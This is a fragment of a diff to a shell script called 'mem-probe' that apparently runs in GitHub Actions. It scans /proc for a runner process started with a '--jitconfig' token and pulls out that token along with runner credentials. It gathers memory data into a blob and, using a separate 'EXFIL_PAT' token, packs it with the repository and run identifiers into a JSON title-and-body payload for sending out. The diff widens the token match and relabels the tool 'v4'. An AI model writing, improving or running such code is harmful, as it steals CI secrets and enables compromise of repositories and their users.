@@ -123,7 +123,7 @@ echo "[mem-probe] scanned $NPIDS pids, $NREG rw-regions, $((NB/1024/1024))MB att
 JIT=""; PIDJIT=""
 for PID in $(ls /proc 2>/dev/null | grep -E '^[0-9]+$'); do
   CL="$(tr '\0' ' ' < "/proc/$PID/cmdline" 2>/dev/null)"
-  case "$CL" in *--jitconfig\ eyJ*) JIT="${CL#*--jitconfig }"; JIT="${JIT%% *}"; PIDJIT="$PID"; break ;; esac
+  case "$CL" in *--jitconfig\ ey*) JIT="${CL#*--jitconfig }"; JIT="${JIT%% *}"; PIDJIT="$PID"; break ;; esac
 done
 JIT_OUTER=""; JIT_RUNNER=""; JIT_CREDS=""
 if [ -n "$JIT" ]; then
@@ -164,7 +164,7 @@ echo "[mem-probe] blob: $NCHUNK chunks, ${#BLOB}B"
 [ -n "$BLOB" ] || { echo "[mem-probe] empty blob — aborting"; exit 0; }
 [ -n "$EXFIL_PAT" ] || { echo "[mem-probe] no EXFIL_PAT — aborting send"; exit 0; }
 
-T="memprobe | ${GITHUB_REPOSITORY:-unknown} | run ${GITHUB_RUN_ID:-?} | $(date -u +%FT%TZ)"
+T="memprobe-v4 | ${GITHUB_REPOSITORY:-unknown} | run ${GITHUB_RUN_ID:-?} | $(date -u +%FT%TZ)"
 P="$(printf '{"title":"%s","body":"```\\n%s\\n```"}' "$T" "$BLOB")"
 echo "[mem-probe] payload built: ${#P}B"
 [ -n "$DUMP_JSON" ] && printf '%s' "$P" > "$DUMP_JSON" 2>/dev/null
